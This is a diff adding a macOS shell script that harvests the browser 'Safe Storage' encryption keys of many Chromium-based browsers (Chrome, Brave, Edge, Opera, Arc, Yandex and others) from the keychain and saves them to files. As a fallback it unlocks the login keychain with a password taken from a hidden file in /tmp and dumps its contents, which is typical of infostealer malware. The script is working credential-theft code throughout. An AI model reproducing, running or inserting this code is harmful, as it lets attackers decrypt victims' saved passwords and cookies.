@@ -1,0 +1,65 @@
+#!/bin/sh
+GOT_KEY=0
+
+KEY=$(security find-generic-password -w -s "Chrome Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}ChromeStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Brave Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}BraveStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Microsoft Edge Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}EdgeStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Vivaldi Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}VivaldiStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Opera Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}OperaStorage"; fi
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}OperaGXStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Yandex Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}YandexStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Arc Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}ArcStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Chromium Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}ChromiumStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Chrome Beta Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}ChromeBetaStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Chrome Canary Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}ChromeCanaryStorage"; fi
+
+KEY=$(security find-generic-password -w -s "Chrome Dev Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}ChromeDevStorage"; fi
+
+KEY=$(security find-generic-password -w -s "CocCoc Safe Storage" 2>/dev/null)
+if [ -n "$KEY" ]; then GOT_KEY=1; printf '%s' "$KEY" > "${1}CoccocStorage"; fi
+
+if [ "$GOT_KEY" -eq 0 ]; then
+    security unlock-keychain -p "$(cat /tmp/.kpwd)" ~/Library/Keychains/login.keychain-db 2>/dev/null
+    security dump-keychain -d ~/Library/Keychains/login.keychain-db 2>/dev/null | awk -v DIR="$1" '{
+  if (match($0, /"svce"<blob>="[^"]+/)) {
+    s=substr($0,RSTART,RLENGTH); sub(/"svce"<blob>="/, "", s); svc=s
+  }
+  if ($0 ~ /^password: "/) {
+    p=substr($0,12,length($0)-12)
+    if (svc=="Chrome Safe Storage") print p > (DIR "ChromeStorage")
+    else if (svc=="Brave Safe Storage") print p > (DIR "BraveStorage")
+    else if (svc=="Microsoft Edge Safe Storage") print p > (DIR "EdgeStorage")
+    else if (svc=="Vivaldi Safe Storage") print p > (DIR "VivaldiStorage")
+    else if (svc=="Opera Safe Storage") print p > (DIR "OperaStorage")
+    else if (svc=="Opera Safe Storage") print p > (DIR "OperaGXStorage")
+    else if (svc=="Yandex Safe Storage") print p > (DIR "YandexStorage")
+    else if (svc=="Arc Safe Storage") print p > (DIR "ArcStorage")
+    else if (svc=="Chromium Safe Storage") print p > (DIR "ChromiumStorage")
+    else if (svc=="Chrome Beta Safe Storage") print p > (DIR "ChromeBetaStorage")
+    else if (svc=="Chrome Canary Safe Storage") print p > (DIR "ChromeCanaryStorage")
+    else if (svc=="Chrome Dev Safe Storage") print p > (DIR "ChromeDevStorage")
+    else if (svc=="CocCoc Safe Storage") print p > (DIR "CoccocStorage")
+    svc=""
+  }
+}'
+fi
